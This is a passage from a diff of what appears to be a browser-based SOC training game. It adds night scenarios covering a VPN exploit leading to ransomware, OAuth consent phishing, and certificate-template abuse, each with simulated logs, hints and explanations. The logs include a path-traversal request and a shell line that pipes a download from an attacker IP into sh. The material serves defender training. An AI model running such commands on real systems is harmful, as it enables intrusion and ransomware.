@@ -41,6 +41,13 @@ h4 small{letter-spacing:0;text-transform:none;font-weight:400;margin-left:6px;op
 .lock{font-family:var(--mono);font-size:11px;color:var(--mu);margin-top:8px}
 .g-S{color:var(--cy)}.g-A{color:var(--ac)}.g-B{color:#9be36a}.g-C{color:var(--am)}.g-D{color:var(--or)}.g-F{color:var(--rd)}
 .foot{color:var(--mu);font-size:12px;margin-top:22px;line-height:1.5}
+.week{margin:26px 2px 10px}.week .wk{display:flex;justify-content:space-between;align-items:baseline;font-family:var(--mono);font-size:12px;letter-spacing:.14em;color:var(--ac)}
+.week .wk span{color:var(--mu);letter-spacing:0}.week .wd{color:var(--mu);font-size:13px;margin-top:4px;line-height:1.45}
+.week.hell .wk b{color:var(--rd);text-shadow:0 0 14px rgba(255,77,109,.35)}
+.night.hell:before{background:var(--rd)}.night.hell .nn{color:var(--rd)}
+.night.hell{background:linear-gradient(180deg,#1c1218,var(--p1))}
+.rank .grow{flex:1}
+.weekdone{border-color:rgba(54,224,160,.4)}.weekdone.hell{border-color:rgba(255,77,109,.5)}
 /* brief */
 .back{color:var(--mu);font-size:14px;margin-bottom:16px}
 .brief h2{font-size:30px;margin:6px 0 10px}
@@ -236,7 +243,7 @@ const HOWTO = [
 const SCN = [
 /* --------------------------------- NIGHT 1 --------------------------------- */
 {
- id:'n1', num:1, name:'Invoice Season',
+ id:'n1', num:1, week:1, name:'Invoice Season',
  tag:'Quarter-end at Harborline Freight. Accounting is working late, and so is someone else.',
  based:'The classic phishing → Kerberoast → DCSync path behind a huge share of ransomware cases. Learn it here, because every other night builds on it.',
  brief:'This is your first overnight on the Harborline Freight SOC desk. Finance is closing the quarter, so accounting staff are online late. That makes it a good night for invoice-themed phishing. The day shift left a busy change calendar.',
@@ -409,7 +416,7 @@ const SCN = [
 },
 /* --------------------------------- NIGHT 2 --------------------------------- */
 {
- id:'n2', num:2, name:'The Interview',
+ id:'n2', num:2, week:1, name:'The Interview',
  tag:'A developer took a "take-home coding test" from a recruiter. It took something home too.',
  based:'The October 2026 Binance theft, which began with fake job interviews and a compromised engineer\u2019s laptop that reached a production service, and the poisoned LiteLLM release pushed through a compromised pipeline the same month.',
  brief:'Harborline\u2019s engineering team runs HarborPay, the platform that pays thousands of carriers every night. Tonight you also cover the cloud and Kubernetes alerts. North Korea-linked crews have been posing as recruiters, and one of your developers has been job hunting.',
@@ -549,7 +556,7 @@ const SCN = [
 },
 /* --------------------------------- NIGHT 3 --------------------------------- */
 {
- id:'n3', num:3, name:'Remote Hands',
+ id:'n3', num:3, week:1, name:'Remote Hands',
  tag:'Your MSP has the keys to everything. Tonight, so does someone else.',
  based:'The ConnectWise ScreenConnect partner-account abuse disclosed Nov 11, 2026, where third-party extensions were the suspected route in, and the Crédit Mutuel Arkéa fraudulent transfers that came through a service provider\u2019s platform.',
  brief:'Harborline\u2019s IT is co-managed by Brightline IT, an MSP that reaches into your machines with the LinkDesk remote-access platform. Treasury releases wires overnight. Threat intel says attackers are getting into remote-access platforms through their add-ons.',
@@ -678,7 +685,7 @@ const SCN = [
 },
 /* --------------------------------- NIGHT 4 --------------------------------- */
 {
- id:'n4', num:4, name:'Cold Chain',
+ id:'n4', num:4, week:1, name:'Cold Chain',
  tag:'Freezers full of pharma. A vendor portal with remote control. A flat network to the hypervisors.',
  based:'The October–November 2026 attacks on refrigeration controllers at French supermarkets and the French blood service, which arrived through an equipment provider, and the overnight wipe of Beget\u2019s management layer that destroyed cloud data and backups.',
  brief:'Harborline\u2019s Wilmington Cold Hub stores pharma and frozen food for clients. Its refrigeration controllers are managed remotely by the vendor Frostline Controls. Behind them, one hypervisor cluster runs the warehouse system, the OT historian and the backups. Your final night is IT, OT and physical all at once.',
@@ -754,7 +761,7 @@ const SCN = [
     {id:'n4c1',t:14,stage:'Initial access (vendor portal)',sev:'Low',src:'OT',title:'Vendor portal session to a pharma freezer controller',
      desc:'The shared Frostline service account opened a portal session to RC-07.',
      req:[],adds:['vendor:FrostlinePortal','user:frostline_svc','ip:176.111.174.26'],
-     ev:[[0,'FrostlinePortal',R`login user=frostline_svc device=RC-07 src=176.111.174.26 mfa=no ticket=none`,1],
+     ev:[[0,'FrostlinePortal',R`login via=FrostlinePortal user=frostline_svc device=RC-07 src=176.111.174.26 mfa=no ticket=none`,1],
          [1,'FrostlinePortal',R`read_config device=RC-07 user=frostline_svc sections=defrost,alarms,network`]],
      hint:'There\u2019s a legitimate Frostline job tonight. Is this it? Check the device, the user and the source.',
      explain:'Real attack. The approved job is on RC-12, done by frost.tech2 with MFA. This is the shared frostline_svc account on the pharma freezer, from an unknown VPS, with no ticket. The vendor\u2019s portal is the route in, like this fall\u2019s refrigeration attacks. Suspend the portal, disable frostline_svc and block the IP.'},
@@ -817,6 +824,1577 @@ const SCN = [
      explain:'Real attack. The 20-minute defrost cycle has pushed pharma lot PH-4471 past its excursion limit. Locking RC-07 earlier would have prevented it.'}
    ]}
  ]
+},
+/* --------------------------------- NIGHT 5 (Week 1) --------------------------------- */
+{
+ id:'n5', num:5, week:1, name:'Harbor Lights',
+ tag:'A storm knocks out power at the port terminal. While everything reboots, someone walks in through the VPN box.',
+ based:'The Santos Port Authority incident (Nov 6, 2026), where files were hit after systems restarted following a power outage; CISA\u2019s late-October 2026 additions of actively exploited VPN-appliance flaws; and the Wyndham app that shipped with a hardcoded database credential.',
+ brief:'A storm took out power at the Wilmington terminal at 22:40. Servers are coming back up, people are locked out, and the noise is deafening. Your edge VPN appliance has a known exploited flaw, and the patch is scheduled for Saturday. Close out Week 1.',
+ intel:[
+  'EdgeGate 22.7 VPN appliances are being actively exploited (auth bypass + command injection). Your patch is scheduled for Saturday.',
+  'Expect a flood of reboot, lockout and agent-offline alerts after the outage. Most of it is the storm.',
+  'The HarborTrack carrier app has a hardcoded API key. Security found it last week, and the fix ships Monday.'
+ ],
+ ents:{
+  'host:VPN-EDGE-01':['Edge VPN appliance (EdgeGate 22.7) · internet-facing · 10.10.0.2',300],
+  'host:TOS-APP-01':['Terminal operating system · crane and gate scheduling · 10.30.1.10',400],
+  'host:FS-PORT-01':['File server · port operations · 10.30.1.20',150],
+  'host:DC-01':['Domain controller · 10.20.0.10',500],
+  'host:UPS-MGMT':['UPS management card · terminal power · 10.30.9.5',30],
+  'host:KIOSK-GATE-3':['Gate kiosk · truck check-in · 10.30.4.13',30],
+  'user:svc_ldapbind':['Service account · VPN appliance LDAP bind (never logs on interactively)',150],
+  'user:n.reyes':['Nina Reyes · Port operations supervisor',40],
+  'user:adm.tran':['Duc Tran (admin) · Domain Admins · leading the restart',120],
+  'key:carrier-app-apikey':['API key hardcoded in the HarborTrack carrier app · reads the customer database',200],
+  'ip:5.181.159.33':['External · VPS · no history',0],
+  'ip:89.44.9.240':['External · VPS · Romania · no history',0]
+ },
+ alias:{'10.10.0.2':'host:VPN-EDGE-01','10.30.1.10':'host:TOS-APP-01','10.30.1.20':'host:FS-PORT-01','10.20.0.10':'host:DC-01','10.30.9.5':'host:UPS-MGMT','10.30.4.13':'host:KIOSK-GATE-3'},
+ bg:[
+  [0.3,'Facilities',R`power outage at the Wilmington terminal 22:40. Generator transfer failed. Utility power restored 22:58. Systems rebooting.`],
+  [0.6,'ITSM',R`CHG-2520 (emergency): restart sequence for TOS-APP-01, FS-PORT-01 and the gate kiosks after the outage. Owner adm.tran.`],
+  [1,'Advisory',R`EdgeGate 22.7 auth bypass + command injection exploited in the wild. Harborline patch CHG-2526 scheduled Saturday 06:00. VPN-EDGE-01 affected.`],
+  [1.5,'ITSM',R`SEC-311: hardcoded API key found in HarborTrack Android app (carrier-app-apikey). Rotation ships with app 5.2 on Monday.`],
+  [2,'UPS',R`UPS-MGMT on_battery=22:40 battery_depleted=22:52 utility_restored=22:58`],
+  [4,'Win 6005',R`host=TOS-APP-01 event log service started (system boot)`],
+  [5,'Win 6005',R`host=FS-PORT-01 event log service started (system boot)`],
+  [26,'Win 4624',R`host=FS-PORT-01 type=10 (RDP) account=HARBORLINE\adm.tran src=10.20.3.21 ref=CHG-2520`],
+  [40,'Win 4779',R`host=FS-PORT-01 account=HARBORLINE\adm.tran note="RDP session disconnected, not logged off"`],
+  [60,'Win 4624',R`host=DC-01 type=3 account=svc_ldapbind src=10.10.0.2 note="LDAP bind for VPN auth" (normal pattern)`]
+ ],
+ noise:[
+  {id:'n5a',t:9,sev:'Medium',src:'Infrastructure',title:'Unexpected shutdown on 14 servers',
+   desc:'Event 6008 (unexpected shutdown) on 14 servers within two minutes.',
+   ev:[[9,'Win 6008',R`hosts=14 (incl. TOS-APP-01, FS-PORT-01) "The previous system shutdown at 22:52 was unexpected."`,1]],
+   hint:'What time did the UPS battery run out?',
+   explain:'False positive. The UPS battery ran out at 22:52, which is when every one of them went down. It\u2019s the storm.'},
+  {id:'n5b',t:34,sev:'Medium',src:'EDR',title:'Security agent offline on FS-PORT-01',
+   desc:'The EDR agent stopped reporting.',
+   ev:[[34,'EDR',R`agent_status host=FS-PORT-01 state=offline last_seen=22:52`,1],[38,'EDR',R`agent_status host=FS-PORT-01 state=online note="agent reconnected after boot"`]],
+   hint:'Did it come back on its own?',
+   explain:'False positive. The agent dropped when the server lost power and reconnected after the boot. Remember what this looks like, because a deliberate stop looks very different.'},
+  {id:'n5c',t:68,sev:'High',src:'Identity',title:'Account lockouts: 9 port operations users',
+   desc:'Nine accounts locked out within five minutes, all from gate kiosks.',
+   ev:[[66,'ITSM',R`REQ-8950 n.reyes: kiosks came back with old cached passwords. Batch unlock + reset for gate users requested.`],
+       [68,'Win 4740',R`host=DC-01 locked_out=9 users caller=KIOSK-GATE-3 (and 3 other kiosks)`,1]],
+   hint:'Check the ITSM queue around the same time.',
+   explain:'False positive. The kiosks came back from the outage with stale cached credentials, and n.reyes already raised REQ-8950.'},
+  {id:'n5d',t:140,sev:'Medium',src:'Network',title:'SNMP configuration write to the UPS controller',
+   desc:'Someone changed the UPS management card\u2019s configuration over SNMP.',
+   ev:[[140,'SNMP',R`set host=UPS-MGMT oid=upsBasicConfig* by=adm.tran src=10.20.3.21 ref=CHG-2520`,1]],
+   hint:'Who made the change, and why?',
+   explain:'False positive. adm.tran is restoring the UPS thresholds after the outage, under the emergency change.'},
+  {id:'n5e',t:232,sev:'Low',src:'Web',title:'Expired TLS certificate on the gate kiosk portal',
+   desc:'Clients are getting certificate errors on the kiosk portal.',
+   ev:[[232,'Web',R`host=KIOSK-GATE-3 cert_cn=gate.harborline.local not_after=2026-11-20 status=expired`,1]],
+   hint:'Hygiene, not hostility.',
+   explain:'False positive. The certificate just expired. Raise a ticket and move on.'}
+ ],
+ chains:[
+  {name:'Main intrusion: VPN appliance → ransomware', main:true, delay:{ent:'ip:5.181.159.33',mins:40},
+   steps:[
+    {id:'n5c1',t:18,stage:'Initial access (edge exploit)',sev:'High',src:'Network',title:'Exploit pattern against the VPN appliance',
+     desc:'A path-traversal request against the appliance API, followed by the web server spawning a shell.',
+     req:[],adds:['host:VPN-EDGE-01','ip:5.181.159.33'],
+     ev:[[0,'EdgeGate',R`httpd POST /api/v1/totp/user-backup-code/../../license/keys-status;id src=5.181.159.33 status=200`,1],
+         [0.4,'EdgeGate',R`process parent=httpd cmd="sh -c curl -s http://5.181.159.33/x | sh" host=VPN-EDGE-01`,1]],
+     hint:'Read the advisory in the logs, then look at the path in that request.',
+     explain:'Real attack. This is the exploit from tonight\u2019s advisory, landing on the unpatched appliance while everyone is busy with the outage. Isolating VPN-EDGE-01 cuts off remote access for the night, which hurts, and is the right call.'},
+    {id:'n5c2',t:52,stage:'Credential access',sev:'Medium',src:'Identity',title:'VPN bind account ran a full directory dump',
+     desc:'The appliance\u2019s LDAP bind account enumerated every user object in the domain.',
+     req:['host:VPN-EDGE-01'],adds:['user:svc_ldapbind'],
+     ev:[[-1,'EdgeGate',R`file_read path=/data/runtime/ldap.conf by=sh host=VPN-EDGE-01`],
+         [0,'LDAP',R`host=DC-01 account=svc_ldapbind src=10.10.0.2 query="(objectClass=user)" attrs=* results=4,812`,1]],
+     hint:'Compare it with the bind account\u2019s normal pattern.',
+     explain:'Real attack. The attacker read the bind password out of the appliance config and dumped the whole directory. Disable svc_ldapbind.'},
+    {id:'n5c3',t:96,stage:'Lateral movement',sev:'High',src:'SIEM',title:'Bind account logged on interactively to a file server',
+     desc:'A service account that only does LDAP binds opened an RDP session.',
+     req:['host:VPN-EDGE-01','user:svc_ldapbind'],adds:['host:FS-PORT-01'],
+     ev:[[0,'Win 4624',R`host=FS-PORT-01 type=10 (RDP) account=HARBORLINE\svc_ldapbind src=10.10.0.2`,1]],
+     hint:'Does this account ever log on like this?',
+     explain:'Real attack. svc_ldapbind should never RDP anywhere. The attacker used the appliance as a pivot into the port network.'},
+    {id:'n5c4',t:148,stage:'Defense evasion',sev:'High',src:'EDR',title:'EDR service stopped by command on FS-PORT-01',
+     desc:'The EDR service was stopped and set to disabled by a user command, not a reboot.',
+     req:['host:FS-PORT-01'],adds:[],
+     ev:[[0,'Win 7040',R`host=FS-PORT-01 service="EDR Sensor" start_type=disabled by=HARBORLINE\svc_ldapbind`,1],
+         [0.2,'Win 7036',R`host=FS-PORT-01 service="EDR Sensor" state=stopped`,1]],
+     hint:'Compare it with the agent-offline alert after the outage.',
+     explain:'Real attack. After the outage the agent came back by itself. This time it was deliberately disabled, which attackers do right before they get loud.'},
+    {id:'n5c5',t:196,stage:'Credential dumping',sev:'Critical',src:'SIEM',title:'LSASS read on FS-PORT-01 (EDR blind)',
+     desc:'With EDR down, Sysmon caught LSASS being read by a renamed tool.',
+     req:['host:FS-PORT-01'],adds:['user:adm.tran'],
+     ev:[[0,'Sysmon 10',R`host=FS-PORT-01 source=C:\ProgramData\svcupd.exe target=lsass.exe access=0x1010`,1]],
+     hint:'Which admin disconnected from FS-PORT-01 tonight without logging off?',
+     explain:'Real attack. adm.tran left an RDP session on FS-PORT-01 during the restart, so his domain admin credential was in memory. Disable adm.tran now.'},
+    {id:'n5c6',t:240,stage:'Ransomware staging',sev:'Critical',src:'Identity',title:'Default Domain Policy modified to run a script on every machine',
+     desc:'A domain-wide GPO now creates a scheduled task on every machine.',
+     req:['user:adm.tran','host:FS-PORT-01'],adds:[],
+     ev:[[0,'Win 5136',R`host=DC-01 object="Default Domain Policy" change="ScheduledTasks.xml added: \Update\svchost.bat" by=HARBORLINE\adm.tran src=10.30.1.20`,1]],
+     hint:'This is a broadcast mechanism. Who is using it, and from where?',
+     explain:'Real attack. GPO deployment is how ransomware reaches every machine at once. Disable adm.tran and isolate FS-PORT-01, or the payload runs.'},
+    {id:'n5c7',t:280,stage:'Impact (ransomware)',sev:'Critical',src:'EDR',title:'Mass encryption: TOS-APP-01 and 40 servers',fatal:true,
+     desc:'Files are being renamed with .harbr across the server estate.',
+     req:[['user:adm.tran','host:FS-PORT-01']],adds:[],
+     ev:[[0,'EDR',R`ransomware behavior hosts=41 incl. TOS-APP-01 extension=.harbr note=README_RESTORE.txt`,1]],
+     hint:'Too late.',
+     explain:'The ransomware ran. It all started with one unpatched edge device on a chaotic night.',
+     lose:'TOS-APP-01 is encrypted along with 40 other servers. Crane and gate scheduling stops, trucks back up onto the highway, and the port runs on paper for a week.'}
+   ]},
+  {name:'Side incident: leaked app key', main:false,
+   steps:[
+    {id:'n5s1',t:120,stage:'Data theft (hardcoded key)',sev:'High',src:'API Gateway',title:'Customer database paged through with the carrier app\u2019s API key',
+     desc:'The app\u2019s embedded key is pulling customer records page by page from a VPS.',
+     req:[],adds:['key:carrier-app-apikey','ip:89.44.9.240'],
+     ev:[[0,'API GW',R`key=carrier-app-apikey src=89.44.9.240 ua=python-requests/2.32 path=/v2/customers?page=1..412 records=41,200`,1]],
+     hint:'Who uses that API with python-requests?',
+     explain:'Real attack. Someone pulled the key out of the public app (SEC-311) and is scraping customers. Revoke it now: the app will break until Monday, but that costs less than the breach.'},
+    {id:'n5s2',t:176,stage:'Bulk exfiltration',sev:'High',src:'API Gateway',title:'Scraping continues: 380,000 records',
+     desc:'The same key and IP are still pulling the customer table.',
+     req:['key:carrier-app-apikey'],adds:[],
+     ev:[[0,'API GW',R`key=carrier-app-apikey src=89.44.9.240 records_total=380,112`,1]],
+     hint:'Revoke the key.',
+     explain:'Real attack. Everything is gone. Revoking the key at the first alert would have saved 340,000 records.'}
+   ]}
+ ]
+},
+/* =============================== WEEK 2 · IDENTITY CRISIS =============================== */
+/* --------------------------------- NIGHT 6 --------------------------------- */
+{
+ id:'n6', num:6, week:2, name:'Consent',
+ tag:'The CFO clicked "Accept" on a PDF viewer. No password was stolen, and that\u2019s the problem.',
+ based:'Illicit OAuth consent-grant attacks against Microsoft 365, a staple of business email compromise. The app\u2019s tokens survive password resets.',
+ brief:'Week 2 is all identity: no malware, just tokens, consent and trust. Tonight the CFO is traveling, accounts payable is clearing the backlog, and someone has registered an app that looks a lot like a PDF tool.',
+ intel:[
+  'Consent-phishing apps ask for mailbox access and offline_access. They don\u2019t need your password.',
+  'Resetting a password does not revoke an OAuth app\u2019s refresh token. Suspend the app itself.',
+  'AP policy: any vendor bank change must be confirmed by phone, using the number on file.'
+ ],
+ ents:{
+  'user:s.park':['Sofia Park · CFO · traveling (London)',80],
+  'user:e.wright':['Evan Wright · Accounts Payable',40],
+  'user:m.ortega':['Marco Ortega · Controller',40],
+  'host:WS-EXEC-01':['CFO laptop · s.park',80],
+  'vendor:InvoiceSync':['OAuth app "InvoiceSync PDF Viewer" · publisher unverified · Mail.ReadWrite, Files.Read.All, offline_access',0],
+  'vendor:DocuSign':['Approved e-signature integration (admin-consented)',150],
+  'ip:194.87.31.12':['External · VPS · no history',0],
+  'ip:81.2.69.142':['External · hotel Wi-Fi · London, UK',40],
+  'domain:invoicesync-app.com':['Domain registered 9 days ago',0]
+ },
+ alias:{},
+ bg:[
+  [0.5,'ITSM',R`Travel: s.park in London Nov 19–22 (FinTrans Summit).`],
+  [1,'ITSM',R`CHG-2601 approved: renew DocuSign enterprise integration (admin consent by IT).`],
+  [1.5,'Policy',R`AP: vendor bank changes require a phone callback to the number on file. No exceptions for executives.`],
+  [3,'Email',R`inbound to=s.park from="InvoiceSync" <noreply@invoicesync-app.com> subject="Shared document: Q4 Board Pack.pdf" link=https://invoicesync-app.com/view`],
+  [14,'Proxy',R`host=WS-EXEC-01 user=s.park GET https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=b7e1…&redirect_uri=https://invoicesync-app.com/cb`],
+  [100,'Email',R`internal from=m.ortega to=e.wright subject="AP backlog: please clear Nordfuel + 6 others by Friday"`]
+ ],
+ noise:[
+  {id:'n6a',t:22,sev:'Medium',src:'Identity',title:'New OAuth application consent: DocuSign',
+   desc:'Tenant-wide admin consent was granted to an enterprise application.',
+   ev:[[22,'Entra ID',R`audit action="Consent to application" app=DocuSign publisher=verified consent_type=admin by=it-admin ref=CHG-2601`,1]],
+   hint:'Verified publisher? Admin or user consent? Ticket?',
+   explain:'False positive. A verified publisher, admin consent, and a change ticket behind it (CHG-2601). This is the legitimate version of what happened tonight.'},
+  {id:'n6b',t:58,sev:'Medium',src:'Identity',title:'Impossible travel: s.park (US → London)',
+   desc:'The CFO\u2019s sign-ins jumped continents.',
+   ev:[[58,'Entra ID',R`signin user=s.park result=success ip=81.2.69.142 loc=London,UK device=compliant mfa=fido2`,1]],
+   hint:'Check the travel calendar.',
+   explain:'False positive. She\u2019s at a conference in London, on a compliant device with a FIDO2 key. The real threat tonight doesn\u2019t need her to sign in at all.'},
+  {id:'n6c',t:128,sev:'Medium',src:'Email',title:'Mailbox rule created for e.wright',
+   desc:'A new rule on an accounts payable mailbox.',
+   ev:[[128,'M365',R`New-InboxRule user=e.wright name="Out of office" action=autoreply client=Outlook desktop`,1]],
+   hint:'What does the rule actually do?',
+   explain:'False positive. It\u2019s an out-of-office auto-reply created in Outlook. It forwards nothing and hides nothing.'},
+  {id:'n6d',t:206,sev:'Medium',src:'Email',title:'Large external email with financial attachments',
+   desc:'The controller emailed 40 MB of ledgers outside the company.',
+   ev:[[206,'Email',R`outbound from=m.ortega to=audit-team@kesslerhart.com attachments=GL_Q3_*.xlsx size=40MB tls=enforced (approved external auditor)`,1]],
+   hint:'Who are Kessler & Hart?',
+   explain:'False positive. These are the external auditors on the approved list, over enforced TLS, at quarter-end.'}
+ ],
+ chains:[
+  {name:'Main intrusion: consent phishing → BEC', main:true, delay:{ent:'ip:194.87.31.12',mins:30},
+   steps:[
+    {id:'n6c1',t:15,stage:'Initial access (OAuth consent)',sev:'Medium',src:'Identity',title:'User consented to an unverified app with mailbox access',
+     desc:'The CFO granted an unverified third-party app read/write access to her mail, her files and offline access.',
+     req:[],adds:['vendor:InvoiceSync'],
+     ev:[[0,'Entra ID',R`audit action="Consent to application" user=s.park app=InvoiceSync publisher=unverified scopes=Mail.ReadWrite,Files.Read.All,offline_access reply_url=https://invoicesync-app.com/cb`,1]],
+     hint:'Would disabling s.park\u2019s password stop an app that holds a refresh token?',
+     explain:'Real attack: an illicit consent grant. The "PDF viewer" now holds a refresh token for the CFO\u2019s mailbox. Suspend InvoiceSync (revoke the grant). Disabling s.park wouldn\u2019t stop the app.'},
+    {id:'n6c2',t:50,stage:'Collection',sev:'Medium',src:'Cloud',title:'App searching the CFO mailbox from a VPS',
+     desc:'The app\u2019s token is running Graph searches for payment keywords from a hosting IP.',
+     req:['vendor:InvoiceSync'],adds:['ip:194.87.31.12'],
+     ev:[[0,'Graph',R`app=InvoiceSync user=s.park src=194.87.31.12 api=/me/messages?$search="wire OR invoice OR bank details" results=3,400`,1]],
+     hint:'The CFO is asleep in London. Who is reading her mail?',
+     explain:'Real attack. The attacker is studying who pays whom. Suspend the app and block the IP.'},
+    {id:'n6c3',t:104,stage:'Defense evasion',sev:'High',src:'Email',title:'Hidden inbox rule created through Graph',
+     desc:'A rule quietly moves replies from the controller and Nordfuel into RSS Feeds.',
+     req:['vendor:InvoiceSync'],adds:[],
+     ev:[[0,'M365',R`New-InboxRule user=s.park name=".." from="m.ortega","@nordfuel.de" moveTo="RSS Feeds" markRead=true client=Graph app=InvoiceSync`,1]],
+     hint:'Compare it with e.wright\u2019s rule. What client created this one?',
+     explain:'Real attack. The attacker hides the replies that would expose the fraud. This rule came from the app, not from Outlook.'},
+    {id:'n6c4',t:160,stage:'Fraud setup',sev:'High',src:'Email',title:'CFO mailbox sent an "urgent bank change" to AP',
+     desc:'An email from the CFO\u2019s real mailbox told AP to update Nordfuel\u2019s bank details and pay today.',
+     req:['vendor:InvoiceSync'],adds:[],
+     ev:[[0,'Exchange',R`send from=s.park to=e.wright subject="RE: Nordfuel - updated bank details, process today" via=Graph app=InvoiceSync src=194.87.31.12`,1]],
+     hint:'It came from her real mailbox. Through what?',
+     explain:'Real attack. It\u2019s the real mailbox, so every filter passes it. Only the sending app gives it away. Warn e.wright through a separate channel and suspend the app.'},
+    {id:'n6c5',t:215,stage:'Theft',sev:'Critical',src:'ERP',title:'Vendor bank change and €640k payment processed',fatal:true,
+     desc:'AP changed Nordfuel\u2019s bank details and released the payment.',
+     req:['vendor:InvoiceSync'],adds:[],
+     ev:[[0,'ERP',R`vendor=Nordfuel AG bank_change=by e.wright (approved by "CFO email") payment=€640,000 released`,1]],
+     hint:'Too late.',
+     explain:'The money went out. No malware and no password were involved, just one click on "Accept".',
+     lose:'€640,000 went to the attacker\u2019s account. AP followed what looked like a CFO instruction from the CFO\u2019s own mailbox. No malware was involved, and no password was stolen.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 7 --------------------------------- */
+{
+ id:'n7', num:7, week:2, name:'Certified',
+ tag:'An HR clerk\u2019s laptop asks the certificate server for a certificate, as the domain admin.',
+ based:'Active Directory Certificate Services misconfigurations ("ESC1"), where a template lets the requester name any user, turning a low-privilege foothold into domain admin.',
+ brief:'Recruiting season: HR is drowning in resumes. Your PKI team has been cleaning up old certificate templates, and not all of them are gone yet.',
+ intel:[
+  'Resume-themed ISO attachments with LNK files are a common loader delivery method.',
+  'Any template that lets the enrollee supply the subject can mint a certificate for anyone. Revoke bad certs at the CA.',
+  'Tonight: CHG-2610 removes old templates. adm.kowalski uses smart card logon from his PAW for maintenance.'
+ ],
+ ents:{
+  'host:WS-HR-05':['Workstation · HR · k.bell · 10.20.10.5',50],
+  'host:CA-01':['Enterprise certificate authority · 10.20.0.30',400],
+  'host:DC-01':['Domain controller · 10.20.0.10',500],
+  'host:PAW-03':['Privileged access workstation · adm.kowalski · 10.20.3.50',80],
+  'user:k.bell':['Kim Bell · HR generalist',40],
+  'user:adm.kowalski':['Ben Kowalski (admin) · Domain Admins',120],
+  'user:j.ruiz':['Jo Ruiz · PKI administrator',40],
+  'user:svc_scep':['Service account · Intune SCEP/NDES connector',120],
+  'user:svc_update':['Account · created tonight · no owner',0],
+  'key:cert-7F3A':['Certificate serial 7F3A… · template HRUserAuth · subject adm.kowalski',0],
+  'ip:91.215.85.4':['External · VPS · no history',0]
+ },
+ alias:{'10.20.10.5':'host:WS-HR-05','10.20.0.30':'host:CA-01','10.20.0.10':'host:DC-01','10.20.3.50':'host:PAW-03'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2610 approved: PKI cleanup. j.ruiz retiring legacy templates (HRUserAuth scheduled for removal next week).`],
+  [1,'ITSM',R`CHG-2612: adm.kowalski firmware maintenance on DC-01 01:30–02:00 from PAW-03 (smart card).`],
+  [2,'Email',R`inbound to=k.bell subject="Application: Senior Logistics Analyst" attachment=Resume_TaylorM.iso size=2.1MB`],
+  [12,'Win 4624',R`host=WS-HR-05 type=2 account=HARBORLINE\k.bell`]
+ ],
+ noise:[
+  {id:'n7a',t:30,sev:'Medium',src:'PKI',title:'Certificate issued with a subject alternative name',
+   desc:'The CA issued a certificate where the requester supplied the SAN.',
+   ev:[[30,'Win 4887',R`host=CA-01 requester=HARBORLINE\svc_scep template=IntuneDevice san=dns:WS-SALES-11.harborline.local issued=yes`,1]],
+   hint:'Who requested it, which template, and is the SAN a device or a user?',
+   explain:'False positive. The Intune SCEP connector is issuing a device certificate for a device. Supplying a SAN is by design for that template.'},
+  {id:'n7b',t:82,sev:'Medium',src:'PKI',title:'Certificate template modified',
+   desc:'A template object in Active Directory was changed.',
+   ev:[[82,'Win 4899',R`host=CA-01 template=LegacyWebServer change=unpublished by=HARBORLINE\j.ruiz ref=CHG-2610`,1]],
+   hint:'Ticket?',
+   explain:'False positive. This is the PKI cleanup in progress (CHG-2610).'},
+  {id:'n7c',t:94,sev:'High',src:'Identity',title:'Certificate logon for a domain admin at night',
+   desc:'adm.kowalski authenticated with a certificate (PKINIT).',
+   ev:[[94,'Win 4768',R`host=DC-01 account=adm.kowalski pre-auth=PKINIT cert_issuer="Harborline Smartcard CA" client=10.20.3.50`,1]],
+   hint:'Which machine, and which certificate issuer?',
+   explain:'False positive. It\u2019s his smart card, from his PAW, inside his change window (CHG-2612). Keep it as the baseline for the next certificate logon.'},
+  {id:'n7d',t:176,sev:'Medium',src:'Identity',title:'RC4 Kerberos ticket for a legacy service',
+   desc:'A service ticket was issued with RC4 encryption.',
+   ev:[[176,'Win 4769',R`host=DC-01 account=svc_scep service=legacy-scan enc=0x17 note="documented exception EXC-044"`,1]],
+   hint:'Is it a burst, or a single documented exception?',
+   explain:'False positive. It\u2019s a single documented legacy exception (EXC-044), not a Kerberoasting burst.'}
+ ],
+ chains:[
+  {name:'Main intrusion: resume ISO → certificate abuse → domain', main:true,
+   steps:[
+    {id:'n7c1',t:16,stage:'Initial access (ISO + LNK)',sev:'High',src:'EDR',title:'Mounted ISO launched a shortcut that ran rundll32',
+     desc:'A resume attachment mounted as a virtual drive. Its .lnk ran rundll32 against a DLL on the same image.',
+     req:[],adds:['host:WS-HR-05','user:k.bell','ip:91.215.85.4'],
+     ev:[[0,'Sysmon 1',R`host=WS-HR-05 user=k.bell parent=explorer.exe image=rundll32.exe cmd="rundll32.exe E:\docs\resume.dll,DllRegisterServer" source_drive=E: (ISO)`,1],
+         [0.5,'Sysmon 3',R`host=WS-HR-05 image=rundll32.exe dst=91.215.85.4:443`,1]],
+     hint:'Resumes are not DLLs.',
+     explain:'Real attack. An ISO plus LNK loader is a classic way to dodge Mark-of-the-Web. Isolate WS-HR-05, disable k.bell and block the IP.'},
+    {id:'n7c2',t:60,stage:'Discovery (PKI)',sev:'Medium',src:'Identity',title:'LDAP enumeration of certificate templates from an HR workstation',
+     desc:'The workstation queried every certificate template and its enrollment permissions.',
+     req:['host:WS-HR-05'],adds:[],
+     ev:[[0,'LDAP',R`host=DC-01 src=10.20.10.5 account=k.bell query="(objectClass=pKICertificateTemplate)" attrs=msPKI-Certificate-Name-Flag,nTSecurityDescriptor`,1]],
+     hint:'Why would HR care about certificate templates?',
+     explain:'Real attack. Tools like Certify do exactly this to find a vulnerable template.'},
+    {id:'n7c3',t:110,stage:'Privilege escalation (ESC1)',sev:'High',src:'PKI',title:'Certificate requested in another user\u2019s name',
+     desc:'k.bell requested a certificate from HRUserAuth with adm.kowalski as the subject.',
+     req:['host:WS-HR-05','user:k.bell'],adds:['key:cert-7F3A'],
+     ev:[[0,'Win 4887',R`host=CA-01 requester=HARBORLINE\k.bell template=HRUserAuth san=upn:adm.kowalski@harborline.local serial=cert-7F3A issued=yes`,1]],
+     hint:'Compare it with the SCEP certificate. Requester versus subject.',
+     explain:'Real attack (ESC1). The legacy template lets the requester name anyone. Revoke cert-7F3A at the CA. Disabling k.bell won\u2019t stop a certificate that authenticates as adm.kowalski.'},
+    {id:'n7c4',t:150,stage:'Domain admin access',sev:'Critical',src:'Identity',title:'Certificate logon as a domain admin from the HR workstation',
+     desc:'PKINIT as adm.kowalski, using the HRUserAuth certificate, from 10.20.10.5.',
